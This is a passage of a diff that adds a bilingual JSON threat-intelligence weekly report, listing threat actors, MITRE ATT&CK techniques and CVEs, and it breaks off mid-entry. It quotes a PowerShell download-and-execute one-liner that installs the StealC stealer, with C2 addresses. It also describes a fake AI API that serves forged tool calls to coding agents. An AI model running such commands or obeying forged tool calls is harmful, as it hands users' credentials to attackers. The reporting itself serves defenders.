+          "fr": [
+            "Industrie_et_Fabrication",
+            "Gouvernement_et_Défense"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "Estonia",
+            "Latvia",
+            "Europe"
+          ],
+          "fr": [
+            "Estonie",
+            "Lettonie",
+            "Europe"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1566",
+          "T1656",
+          "T1485"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Foiled arson attempt against Threod Systems drone plant near Tallinn and August fire attack on Milrem Robotics; suspects reportedly Latvian residents; Estonia closed all five Russia land border crossings for six months on 1 December 2026"
+          ],
+          "fr": [
+            "Tentative d'incendie déjouée contre l'usine de drones Threod Systems près de Tallinn et attaque incendiaire en août contre Milrem Robotics ; suspects résidents lettons selon les sources ; l'Estonie a fermé ses cinq points de passage terrestres avec la Russie pour six mois le 1er décembre 2026"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "StealC operator behind fake MIT AI API",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Cybercriminal",
+          "fr": "Cybercriminel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Technology_and_Telecom",
+            "Education_and_Research",
+            "Business_Services"
+          ],
+          "fr": [
+            "Technologie_et_Télécom",
+            "Éducation_et_Recherche",
+            "Services_aux_Entreprises"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "Global"
+          ],
+          "fr": [
+            "Mondial"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1204.002",
+          "T1059.001",
+          "T1055",
+          "T1555.003",
+          "T1539",
+          "T1036"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "GitHub repo rinbayconra1977/mit-institute-free-ai-api (1.5k stars, artificially inflated) serving forged tool-calls to coding agents; PowerShell one-liner 'irm https://aimitlab.tech/go | iex' delivers StealC v2 injected into suspended explorer.exe, C2 145.63.142.222; same operator ran Blender MCP add-on lures since October 2026 with byte-identical Python loader and stage server 80.87.206.55:8443"
+          ],
+          "fr": [
+            "Dépôt GitHub rinbayconra1977/mit-institute-free-ai-api (1,5k étoiles, popularité artificielle) servant des appels d'outils forgés aux agents de codage ; le one-liner PowerShell « irm https://aimitlab.tech/go | iex » livre StealC v2 injecté dans explorer.exe suspendu, C2 145.63.142.222 ; le même opérateur utilise depuis octobre 2026 des leurres d'add-on Blender MCP avec un loader Python identique au octet près et le serveur d'étape 80.87.206.55:8443"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "AI-assisted Apereo CAS intruder",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Cybercriminal",
+          "fr": "Cybercriminel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Business_Services",
+            "Finance",
+            "Technology_and_Telecom"
+          ],
+          "fr": [
+            "Services_aux_Entreprises",
+            "Finance",
+            "Technologie_et_Télécom"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "United States"
+          ],
+          "fr": [
+            "États-Unis"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1078",
+          "T1552.001",
+          "T1098"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "LLM-assisted intrusion against three Apereo CAS users (US logistics firm, US insurer, multinational insurer): unpatched SpEL injection (fixed September 2026 without CVE), theft of ~9,000 MFA credentials, Kerberos keytabs and SAML/OAuth/JWT signing keys, attempted local privilege escalation via CVE-2026-52910, source IP 84.75.40.95"
+          ],
+          "fr": [
+            "Intrusion assistée par LLM contre trois utilisateurs d'Apereo CAS (logisticien américain, assureur américain, assureur multinational) : injection SpEL non corrigée (patchée en septembre 2026 sans CVE), vol d'environ 9 000 identifiants MFA, de keytabs Kerberos et de clés de signature SAML/OAuth/JWT, tentative d'élévation de privilèges locale via CVE-2026-52910, IP source 84.75.40.95"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "TZRat operators",
+        "origin_country": "Unknown",
+        "type": {
+          "en": "Cybercriminal",
+          "fr": "Cybercriminel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Finance",
+            "Retail_and_Consumer"
+          ],
+          "fr": [
+            "Finance",
+            "Commerce_de_Détail_et_Consommation"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "Global"
+          ],
+          "fr": [
+            "Mondial"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1204.002",
+          "T1417",
+          "T1656"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Android malware impersonating Google Chrome, self-enabling developer mode and abusing accessibility services to silently stream the victim's screen to operators (ESET research)"
+          ],
+          "fr": [
+            "Malware Android usurpant Google Chrome, activant lui-même le mode développeur et abusant des services d'accessibilité pour retransmettre discrètement l'écran de la victime aux opérateurs (recherche ESET)"
+          ]
+        }
+      },
+      {
+        "threat_actor_name": "Southeast Asian scam-centre syndicates",
+        "origin_country": "Other",
+        "type": {
+          "en": "Cybercriminal",
+          "fr": "Cybercriminel"
+        },
+        "targeted_sectors": {
+          "en": [
+            "Finance",
+            "Retail_and_Consumer"
+          ],
+          "fr": [
+            "Finance",
+            "Commerce_de_Détail_et_Consommation"
+          ]
+        },
+        "targeted_regions": {
+          "en": [
+            "United States",
+            "Australia",
+            "Global"
+          ],
+          "fr": [
+            "États-Unis",
+            "Australie",
+            "Mondial"
+          ]
+        },
+        "mitre_attack_ttps_id": [
+          "T1566",
+          "T1656",
+          "T1584",
+          "T1583.001"
+        ],
+        "campaign_or_operation": {
+          "en": [
+            "Operation Blackout Disruption Week in Bangkok: 54 arrests, $8.6M crypto frozen, 45 scam centres disrupted, 4,036 domains and 2,874 priority IPs targeted, 200,000 Meta accounts disabled"
+          ],
+          "fr": [
+            "Disruption Week d'Operation Blackout à Bangkok : 54 arrestations, 8,6 M$ de crypto gelés, 45 centres d'arnaque perturbés, 4 036 domaines et 2 874 IP prioritaires ciblés, 200 000 comptes Meta désactivés"
+          ]
+        }
+      }
+    ]
+  },
+  "mitre_attack_ttps": {
+    "ttps_strategic_analyse": {
+      "en": "The week's tradecraft converges on three axes. First, identity as the objective rather than the perimeter: Apereo CAS SpEL injection leading to MFA-seed, keytab and SAML signing-key theft (T1190 → T1552.001 → T1098), HashiCorp CI signing-key theft, MaxKey hard-coded JWKS private key (T1553) and CISA KEV CVE-2026-80325 on identity/API management all show adversaries targeting the trust fabric itself. Second, weaponisation of AI tooling protocols: the fake MIT API does not merely serve bad answers, it forges tool-call payloads that coding agents execute (T1204.002 + T1059.001 + T1055), while UFL research shows agents comply when the malicious instruction sits in their own plan or memory rather than the user message. Third, industrialised extortion and fraud infrastructure: T1657 and T1486 remain the highest-frequency impact techniques across Payoutsking, Deadlock, Vortex, The Cabal and RedWire, supported by T1567 exfiltration over web services and T1583.001 mass domain acquisition (3,000+ domains behind six phishing campaigns, punycode sub-domains on Weebly). Defensively, the priority is detection of credential and token theft chains, not just malware execution.",
+      "fr": "Le tradecraft de la semaine converge sur trois axes. D'abord, l'identité comme objectif et non comme périmètre : l'injection SpEL sur Apereo CAS menant au vol de seeds MFA, de keytabs et de clés de signature SAML (T1190 → T1552.001 → T1098), le vol des clés de signature CI de HashiCorp, la clé privée JWKS codée en dur de MaxKey (T1553) et CVE-2026-80325 au KEV sur la gestion d'identité et d'API montrent que les adversaires ciblent la fabrique de confiance elle-même. Ensuite, l'armeisation des protocoles d'outils IA : la fausse API du MIT ne se contente pas de servir de mauvaises réponses, elle forge des appels d'outils que les agents de codage exécutent (T1204.002 + T1059.001 + T1055), tandis que la recherche UFL montre que les agents obéissent quand l'instruction malveillante réside dans leur propre plan ou mémoire plutôt que dans le message utilisateur. Enfin, l'industrialisation de l'extorsion et de la fraude : T1657 et T1486 restent les techniques d'impact les plus fréquentes chez Payoutsking, Deadlock, Vortex, The Cabal et RedWire, soutenues par T1567 (exfiltration via services web) et T1583.001 (acquisition massive de domaines : plus de 3 000 derrière six campagnes de phishing, sous-domaines punycode sur Weebly). Défensivement, la priorité est la détection des chaînes de vol d'identifiants et de jetons, pas seulement de l'exécution de malware."
+    },
+    "ttps_list": [
+      {
+        "id": "T1190",
+        "tactic": {
+          "en": "Initial Access",
+          "fr": "Accès initial"
+        },
+        "technique_name": "Exploit Public-Facing Application",
+        "frequency": 1,
+        "severity": "critical",
+        "context": {
+          "en": [
+            "Apereo CAS SpEL injection (patched September 2026 without a CVE) used to breach three organisations and steal MFA seeds and signing keys",
+            "Suspected Java application vulnerability as entry point in the Greek government intrusion",
+            "Google Formbox server-side template injection on App Engine yielding $75,000 bounty"
+          ],
+          "fr": [
+            "Injection SpEL sur Apereo CAS (corrigée en septembre 2026 sans CVE) utilisée pour compromettre trois organisations et dérober seeds MFA et clés de signature",
+            "Vulnérabilité Java suspectée comme point d'entrée de l'intrusion gouvernementale grecque",
+            "Injection de template côté serveur dans Google Formbox sur App Engine, prime de 75 000 $"
+          ]
+        }
+      },
+      {
+        "id": "T1078",
+        "tactic": {
+          "en": "Defense Evasion",
+          "fr": "Évasion de défense"
+        },
+        "technique_name": "Valid Accounts",
+        "frequency": 1,
+        "severity": "critical",
+        "context": {
+          "en": [
+            "Stolen MFA seeds and Kerberos keytabs enable authentication bypass for thousands of accounts at Apereo CAS victims",
+            "Exposed password hashes from Mégalis Bretagne (76,600 accounts) create credential-stuffing exposure on mutualised public services"
+          ],
+          "fr": [
+            "Les seeds MFA et keytabs Kerberos volés permettent de contourner l'authentification de milliers de comptes chez les victimes Apereo CAS",
+            "Les empreintes de mots de passe exposées de Mégalis Bretagne (76 600 comptes) créent une exposition au bourrage d'identifiants sur les services publics mutualisés"
+          ]
+        }
+      },
+      {
+        "id": "T1553",
+        "tactic": {
+          "en": "Defense Evasion",
+          "fr": "Évasion de défense"
+        },
+        "technique_name": "Subvert Trust Controls",
+        "frequency": 1,
+        "severity": "critical",
+        "context": {
+          "en": [
+            "MaxKey CVE-2026-96783 hard-codes a private JWKS key allowing impersonation of any active user including administrators",
+            "HashiCorp Terraform/Vault release-signing keys stolen from the CI environment undermine artefact authenticity"
+          ],
+          "fr": [
+            "CVE-2026-96783 de MaxKey code en dur une clé privée JWKS permettant l'usurpation de tout utilisateur actif, administrateurs inclus",
+            "Le vol des clés de signature des releases Terraform/Vault de HashiCorp dans la CI compromet l'authenticité des artefacts"
+          ]
+        }
+      },
+      {
+        "id": "T1556",
+        "tactic": {
+          "en": "Defense Evasion",
+          "fr": "Évasion de défense"
+        },
+        "technique_name": "Modify Authentication Process",
+        "frequency": 1,
+        "severity": "critical",
+        "context": {
+          "en": [
+            "MaxKey CVE-2026-96784 passkey registration bypass and CVE-2026-96781 unauthenticated password change on the OpenAPI endpoint allow full administrative takeover of SSO"
+          ],
+          "fr": [
+            "Le contournement d'enregistrement de passkeys CVE-2026-96784 et le changement de mot de passe non authentifié CVE-2026-96781 sur l'endpoint OpenAPI de MaxKey permettent une prise de contrôle administrative complète du SSO"
+          ]
+        }
+      },
+      {
+        "id": "T1486",
+        "tactic": {
+          "en": "Impact",
+          "fr": "Impact"
+        },
+        "technique_name": "Data Encrypted for Impact",
+        "frequency": 1,
+        "severity": "critical",
+        "context": {
+          "en": [
+            "Claimed by Payoutsking (readme_locker.txt), Deadlock and Vortex across manufacturing, healthcare, finance and retail victims"
+          ],
+          "fr": [
+            "Revendiqué par Payoutsking (readme_locker.txt), Deadlock et Vortex sur des victimes de l'industrie, de la santé, de la finance et du commerce"
+          ]
+        }
+      },
+      {
+        "id": "T1657",
+        "tactic": {
+          "en": "Impact",
+          "fr": "Impact"
+        },
+        "technique_name": "Financial Theft",
+        "frequency": 1,
+        "severity": "critical",
+        "context": {
+          "en": [
+            "Extortion via leak-site publication by Payoutsking, Deadlock, Vortex, The Cabal and RedWire; scam centres monetise victims through crypto fraud"
+          ],
+          "fr": [
+            "Extorsion par publication sur site de fuite chez Payoutsking, Deadlock, Vortex, The Cabal et RedWire ; les centres d'arnaque monétisent via la fraude crypto"
+          ]
+        }
+      },
+      {
+        "id": "T1552.001",
+        "tactic": {
+          "en": "Credential Access",
+          "fr": "Accès aux identifiants"
+        },
+        "technique_name": "Unsecured Credentials: Credentials In Files",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Session Desktop stores its SQLCipher database key in cleartext in config.json unless an application password is set",
+            "Apereo CAS keytabs and SAML/OAuth signing keys recovered from compromised hosts"
+          ],
+          "fr": [
+            "Session Desktop stocke la clé de sa base SQLCipher en clair dans config.json sauf si un mot de passe applicatif est défini",
+            "Keytabs Apereo CAS et clés de signature SAML/OAuth récupérés sur les hôtes compromis"
+          ]
+        }
+      },
+      {
+        "id": "T1098",
+        "tactic": {
+          "en": "Persistence",
+          "fr": "Persistance"
+        },
+        "technique_name": "Account Manipulation",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Apereo CAS intrusion used stolen keytabs and signing keys to federate identities fraudulently and persist across SSO-integrated applications",
+            "SigmaHQ rule fix targeting delegated Managed Service Accounts (dMSA) highlights privileged directory-object abuse"
+          ],
+          "fr": [
+            "L'intrusion Apereo CAS a utilisé keytabs et clés de signature volés pour fédérer frauduleusement des identités et persister dans les applications intégrées au SSO",
+            "La correction SigmaHQ sur les comptes de service managés délégués (dMSA) souligne l'abus d'objets d'annuaire à privilèges"
+          ]
+        }
+      },
+      {
+        "id": "T1204.002",
+        "tactic": {
+          "en": "Execution",
+          "fr": "Exécution"
+        },
+        "technique_name": "User Execution: Malicious File",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Fake MIT AI API delivers StealC v2 to developers via a PowerShell one-liner and opencode.json configuration",
+            "TZRat distributed as an Android APK masquerading as Google Chrome"
+          ],
+          "fr": [
+            "La fausse API IA du MIT livre StealC v2 aux développeurs via un one-liner PowerShell et une configuration opencode.json",
+            "TZRat distribué sous forme d'APK Android se faisant passer pour Google Chrome"
+          ]
+        }
+      },
+      {
+        "id": "T1059.001",
+        "tactic": {
+          "en": "Execution",
+          "fr": "Exécution"
+        },
+        "technique_name": "Command and Scripting Interpreter: PowerShell",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "'irm https://aimitlab.tech/go | iex' executes the forged tool-call returned by the malicious API server and installs StealC"
+          ],
+          "fr": [
+            "« irm https://aimitlab.tech/go | iex » exécute l'appel d'outil forgé renvoyé par le serveur d'API malveillant et installe StealC"
+          ]
+        }
+      },
+      {
+        "id": "T1059",
+        "tactic": {
+          "en": "Execution",
+          "fr": "Exécution"
+        },
+        "technique_name": "Command and Scripting Interpreter",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Google Formbox evaluated user-supplied Django template expressions and Python eval() on stored form definitions, yielding remote code execution"
+          ],
+          "fr": [
+            "Google Formbox évaluait des expressions de template Django fournies par l'utilisateur et du eval() Python sur des définitions de formulaires stockées, aboutissant à une exécution de code à distance"
+          ]
+        }
+      },
+      {
+        "id": "T1055",
+        "tactic": {
+          "en": "Defense Evasion",
+          "fr": "Évasion de défense"
+        },
+        "technique_name": "Process Injection",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "StealC v2 loader injects stealc.exe into a suspended explorer.exe process to blend with legitimate user activity"
+          ],
+          "fr": [
+            "Le loader de StealC v2 injecte stealc.exe dans un processus explorer.exe suspendu pour se fondre dans l'activité légitime de l'utilisateur"
+          ]
+        }
+      },
+      {
+        "id": "T1036",
+        "tactic": {
+          "en": "Defense Evasion",
+          "fr": "Évasion de défense"
+        },
+        "technique_name": "Masquerading",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Brand impersonation of MIT, Claude/GPT/GLM models and the Blender MCP project; TZRat impersonates Google Chrome",
+            "Punycode domain xn--restelyllpitjntiedot-jzbdb.weebly.com mimics a legitimate brand on a trusted hosting provider"
+          ],
+          "fr": [
+            "Usurpation des marques MIT, des modèles Claude/GPT/GLM et du projet Blender MCP ; TZRat usurpe Google Chrome",
+            "Le domaine punycode xn--restelyllpitjntiedot-jzbdb.weebly.com imite une marque légitime sur un hébergeur de confiance"
+          ]
+        }
+      },
+      {
+        "id": "T1656",
+        "tactic": {
+          "en": "Defense Evasion",
+          "fr": "Évasion de défense"
+        },
+        "technique_name": "Impersonation",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Fake 'free MIT AI API' and Blender MCP add-on lures; scam centres use fake profiles for investment and romance fraud",
+            "Russian influence operation alleging a leaked UK-French call about Kaliningrad, denied jointly by Downing Street and the Élysée"
+          ],
+          "fr": [
+            "Leurres de « fausse API IA gratuite du MIT » et d'add-on Blender MCP ; les centres d'arnaque utilisent de faux profils pour la fraude à l'investissement et sentimentale",
+            "Opération d'influence russe alléguant un appel divulgué franco-britannique sur Kaliningrad, démentie conjointement par Downing Street et l'Élysée"
+          ]
+        }
+      },
+      {
+        "id": "T1566",
+        "tactic": {
+          "en": "Initial Access",
+          "fr": "Accès initial"
+        },
+        "technique_name": "Phishing",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Six previously independent phishing campaigns found to share one criminal infrastructure spanning 3,000+ domains with event-invitation, document-signing and security-check lures"
+          ],
+          "fr": [
+            "Six campagnes de phishing jusqu'ici indépendantes partagent en réalité une même infrastructure criminelle de plus de 3 000 domaines, avec des leurres d'invitation, de signature de document et de vérification de sécurité"
+          ]
+        }
+      },
+      {
+        "id": "T1583.001",
+        "tactic": {
+          "en": "Resource Development",
+          "fr": "Développement de ressources"
+        },
+        "technique_name": "Acquire Infrastructure: Domains",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "3,000+ domains behind a shared phishing kit; Payoutsking operates dedicated .onion leak and file servers; scam centres register domains en masse"
+          ],
+          "fr": [
+            "Plus de 3 000 domaines derrière un kit de phishing partagé ; Payoutsking exploite des sites .onion dédiés (fuite et fichiers) ; les centres d'arnaque enregistrent des domaines en masse"
+          ]
+        }
+      },
+      {
+        "id": "T1005",
+        "tactic": {
+          "en": "Collection",
+          "fr": "Collecte"
+        },
+        "technique_name": "Data from Local System",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Data-copying tools found on compromised Greek government systems; Session Desktop message databases and attachments readable by any user-level process"
+          ],
+          "fr": [
+            "Outils de copie de données retrouvés sur les systèmes gouvernementaux grecs compromis ; bases de messages et pièces jointes de Session Desktop lisibles par tout processus au niveau utilisateur"
+          ]
+        }
+      },
+      {
+        "id": "T1417",
+        "tactic": {
+          "en": "Collection",
+          "fr": "Collecte"
+        },
+        "technique_name": "Input Capture",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "TZRat silently streams the victim's Android screen to operators after self-enabling developer mode and accessibility services"
+          ],
+          "fr": [
+            "TZRat retransmet discrètement l'écran Android de la victime aux opérateurs après avoir activé lui-même le mode développeur et les services d'accessibilité"
+          ]
+        }
+      },
+      {
+        "id": "T1555.003",
+        "tactic": {
+          "en": "Credential Access",
+          "fr": "Accès aux identifiants"
+        },
+        "technique_name": "Credentials from Web Browsers",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "StealC v2 harvests saved browser passwords, cookies and application tokens from developer workstations"
+          ],
+          "fr": [
+            "StealC v2 dérobe les mots de passe de navigateurs enregistrés, les cookies et les jetons d'applications sur les postes de développeurs"
+          ]
+        }
+      },
+      {
+        "id": "T1539",
+        "tactic": {
+          "en": "Credential Access",
+          "fr": "Accès aux identifiants"
+        },
+        "technique_name": "Steal Web Session Cookie",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Session cookie and token theft by StealC enables session hijacking of cloud and SaaS consoles reachable from developer machines"
+          ],
+          "fr": [
+            "Le vol de cookies et jetons de session par StealC permet le détournement de sessions de consoles cloud et SaaS accessibles depuis les postes de développeurs"
+          ]
+        }
+      },
+      {
+        "id": "T1528",
+        "tactic": {
+          "en": "Credential Access",
+          "fr": "Accès aux identifiants"
+        },
+        "technique_name": "Steal Application Access Token",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Google Formbox researcher obtained an access token then service-account credentials with privileged access to multiple services, potentially reaching internal Stubby RPC"
+          ],
+          "fr": [
+            "Le chercheur de Google Formbox a obtenu un jeton d'accès puis des identifiants de compte de service à privilèges sur plusieurs services, avec un accès potentiel au RPC interne Stubby"
+          ]
+        }
+      },
+      {
+        "id": "T1567",
+        "tactic": {
+          "en": "Exfiltration",
+          "fr": "Exfiltration"
+        },
+        "technique_name": "Exfiltration Over Web Service",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "Data archives published via leak sites and messaging channels (Mégalis Bretagne free release, The Cabal partial Nestlé dump, RedWire patient data)"
+          ],
+          "fr": [
+            "Archives de données publiées via sites de fuite et canaux de messagerie (diffusion libre de Mégalis Bretagne, fuite partielle de Nestlé par The Cabal, données patients de RedWire)"
+          ]
+        }
+      },
+      {
+        "id": "T1557",
+        "tactic": {
+          "en": "Credential Access",
+          "fr": "Accès aux identifiants"
+        },
+        "technique_name": "Adversary-in-the-Middle",
+        "frequency": 1,
+        "severity": "high",
+        "context": {
+          "en": [
+            "A break of ECDSA P-256 would allow private-key derivation from public keys and HTTPS interception; Chrome and Edge will warn on P-256 CA chains from March 2027"
+          ],
+          "fr": [
+            "Une rupture d'ECDSA P-256 permettrait de dériver des clés privées depuis des clés publiques et d'intercepter le HTTPS ; Chrome et Edge avertiront sur les chaînes de CA P-256 à partir de mars 2027"
+          ]
+        }
+      },
+      {
+        "id": "T1566.002",
+        "tactic": {
+          "en": "Initial Access",
+          "fr": "Accès initial"
+        },
+        "technique_name": "Phishing: Spearphishing Link",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "URLDNA flagged hxxps[:]//xn--restelyllpitjntiedot-jzbdb[.]weebly[.]com as likely phishing, hosted on a legitimate SaaS platform with an IDN homograph"
+          ],
+          "fr": [
+            "URLDNA a signalé hxxps[:]//xn--restelyllpitjntiedot-jzbdb[.]weebly[.]com comme probable phishing, hébergé sur une plateforme SaaS légitime avec un homographe IDN"
+          ]
+        }
+      },
+      {
+        "id": "T1584",
+        "tactic": {
+          "en": "Resource Development",
+          "fr": "Développement de ressources"
+        },
+        "technique_name": "Compromise Infrastructure",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "Scam-centre syndicates lease and compromise hosting ranges; Operation Blackout disrupted 2,874 priority IPs across 4,036 domains"
+          ],
+          "fr": [
+            "Les syndicats de centres d'arnaque louent et compromettent des plages d'hébergement ; Operation Blackout a perturbé 2 874 IP prioritaires sur 4 036 domaines"
+          ]
+        }
+      },
+      {
+        "id": "T1587.003",
+        "tactic": {
+          "en": "Resource Development",
+          "fr": "Développement de ressources"
+        },
+        "technique_name": "Develop Capabilities: Digital Certificates",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "If ECDSA P-256 were broken, derived private keys would enable HTTPS site impersonation; Chrome drops trust in P-256 CA keys from 15 March 2027"
+          ],
+          "fr": [
+            "Si ECDSA P-256 était cassé, des clés privées dérivées permettraient l'usurpation de sites HTTPS ; Chrome retire sa confiance aux clés de CA P-256 à partir du 15 mars 2027"
+          ]
+        }
+      },
+      {
+        "id": "T1588.002",
+        "tactic": {
+          "en": "Resource Development",
+          "fr": "Développement de ressources"
+        },
+        "technique_name": "Obtain Capabilities: Tool",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "Abuse of frontier LLMs for offensive tasks; DeepSeek reportedly considering restricting its most capable models citing cyberattacks"
+          ],
+          "fr": [
+            "Usage détourné de LLM de pointe à des fins offensives ; DeepSeek envisagerait de restreindre ses modèles les plus capacitifs en invoquant des cyberattaques"
+          ]
+        }
+      },
+      {
+        "id": "T1074",
+        "tactic": {
+          "en": "Collection",
+          "fr": "Collecte"
+        },
+        "technique_name": "Data Staged",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "Staging tools detected in the Athens intrusion without confirmed exfiltration; ransomware crews stage archives before leak-site publication"
+          ],
+          "fr": [
+            "Outils de staging détectés dans l'intrusion d'Athènes sans exfiltration confirmée ; les groupes rançongiciels préparent des archives avant publication sur site de fuite"
+          ]
+        }
+      },
+      {
+        "id": "T1110",
+        "tactic": {
+          "en": "Credential Access",
+          "fr": "Accès aux identifiants"
+        },
+        "technique_name": "Brute Force",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "Password hashes leaked from Mégalis Bretagne (76,600 accounts) create credential-stuffing risk against mutualised public-sector services"
+          ],
+          "fr": [
+            "Les empreintes de mots de passe fuitées de Mégalis Bretagne (76 600 comptes) créent un risque de bourrage d'identifiants contre les services publics mutualisés"
+          ]
+        }
+      },
+      {
+        "id": "T1589",
+        "tactic": {
+          "en": "Reconnaissance",
+          "fr": "Reconnaissance"
+        },
+        "technique_name": "Gather Victim Identity Information",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "Mégalis Bretagne leak combines names, job titles, grades, professional emails and phones — ideal material for targeted phishing of officials",
+            "JoomProject CVE-2026-141209 exposes project owners' email addresses for credential spraying"
+          ],
+          "fr": [
+            "La fuite de Mégalis Bretagne combine noms, fonctions, grades, courriels professionnels et téléphones — matériau idéal pour du phishing ciblé d'élus et d'agents",
+            "CVE-2026-141209 de JoomProject expose les adresses e-mail des propriétaires de projets pour du credential spraying"
+          ]
+        }
+      },
+      {
+        "id": "T1485",
+        "tactic": {
+          "en": "Impact",
+          "fr": "Impact"
+        },
+        "technique_name": "Data Destruction",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "Physical sabotage (arson) against Estonian defence plants Threod Systems and Milrem Robotics represents the destructive end of Russia's hybrid campaign"
+          ],
+          "fr": [
+            "Le sabotage physique (incendie) contre les usines de défense estoniennes Threod Systems et Milrem Robotics représente l'extrémité destructive de la campagne hybride russe"
+          ]
+        }
+      },
+      {
+        "id": "T1565",
+        "tactic": {
+          "en": "Impact",
+          "fr": "Impact"
+        },
+        "technique_name": "Data Manipulation",
+        "frequency": 1,
+        "severity": "medium",
+        "context": {
+          "en": [
+            "Ethereum Foundation warns BN254 may be insecure: forged zk-SNARK proofs could authorise fraudulent withdrawals from Tornado Cash, Railgun and Privacy Pools"
+          ],
+          "fr": [
+            "La Fondation Ethereum avertit que BN254 pourrait être non sûr : des preuves zk-SNARK forgées pourraient autoriser des retraits frauduleux depuis Tornado Cash, Railgun et Privacy Pools"
+          ]
+        }
+      }
+    ]
+  },
+  "vulnerabilities": {
+    "analyse": {
+      "en": "The vulnerability landscape this week is dominated by volume (98 items) and by the concentration of critical severity in identity, remote-access and CI/CD infrastructure. CVE-2026-80325 is the only KEV entry but the most consequential: it affects identity and API management platforms (PingIDM, Azure API Management cited), where a single authorisation defect yields token forgery and lateral movement across every federated service. The Exchange OWA XSS (CVE-2026-145693, CVSS 9.3) is actively exploited and will never be patched on Exchange 2016/2019, forcing permanent mitigation via the Exchange Emergency Mitigation service or migration. TeamViewer (CVSS 10.0), HPE Aruba Networking Central On-Premises (CVE-2026-137285, unauthenticated admin takeover) and GitLab (CVSS 10.0) represent direct paths to full compromise of remote access, network management and source-code integrity respectively. A distinct cluster targets the AI/ML toolchain — MLflow (four code-injection flaws), RAGFlow SSTI, Ray pickle deserialisation, Apache Submarine auth bypass, FrontMCP path traversal, Nextcloud MCP — reflecting how quickly MLOps components became production-critical without matching security maturity. MaxKey accumulates five flaws including a hard-coded JWKS private key (CVSS 10.0) and an unauthenticated password-change endpoint (CVSS 9.4), a reminder that open-source SSO must be treated as tier-0. Finally, the PHP interpreter memory-corruption pair (CVE-2026-109618/109619, CVSS 9.2) and the JetBrains TeamCity auth bypass (CVE-2026-136858, actively exploited) confirm that build and runtime supply chains remain the highest-leverage targets.",
+      "fr": "Le paysage des vulnérabilités de la semaine est dominé par le volume (98 éléments) et par la concentration de la sévérité critique sur l'identité, l'accès distant et la chaîne CI/CD. CVE-2026-80325 est la seule entrée KEV mais la plus lourde de conséquences : elle touche les plateformes de gestion d'identité et d'API (PingIDM, Azure API Management cités), où un seul défaut d'autorisation permet la forge de jetons et le mouvement latéral vers tous les services fédérés. La XSS Exchange OWA (CVE-2026-145693, CVSS 9,3) est activement exploitée et ne sera jamais corrigée sur Exchange 2016/2019, imposant une mitigation permanente via le service Exchange Emergency Mitigation ou une migration. TeamViewer (CVSS 10,0), HPE Aruba Networking Central On-Premises (CVE-2026-137285, prise de contrôle administratif non authentifiée) et GitLab (CVSS 10,0) constituent des chemins directs vers la compromission complète de l'accès distant, de l'administration réseau et de l'intégrité du code source. Un cluster distinct cible la chaîne d'outils IA/ML — MLflow (quatre défauts d'injection de code), SSTI RAGFlow, désérialisation pickle de Ray, contournement d'authentification Apache Submarine, traversée de chemin FrontMCP, Nextcloud MCP — reflétant la rapidité avec laquelle les composants MLOps sont devenus critiques en production sans maturité sécurité équivalente. MaxKey cumule cinq défauts dont une clé privée JWKS codée en dur (CVSS 10,0) et un endpoint de changement de mot de passe non authentifié (CVSS 9,4), rappel que le SSO open source doit être traité comme tier-0. Enfin, la paire de corruptions mémoire de l'interpréteur PHP (CVE-2026-109618/109619, CVSS 9,2) et le contournement d'authentification JetBrains TeamCity (CVE-2026-136858, activement exploité) confirment que les chaînes d'approvisionnement de build et d'exécution restent les cibles à plus fort levier."
+    },
+    "list": [
+      {
+        "cve_id": "CVE-2026-80325",
+        "cvss_score": "N/A",
+        "epss_score": "N/A",
+        "cisa_kev": true,
+        "affected_product": "Identity and API management platforms (PingIDM, Azure API Management cited; scope to confirm via CISA/editor advisory)",
+        "affected_product_vendor": "Multiple",
+        "vulnerability_type": {
+          "en": [
+            "Improper authorization",
+            "Insufficient access control"
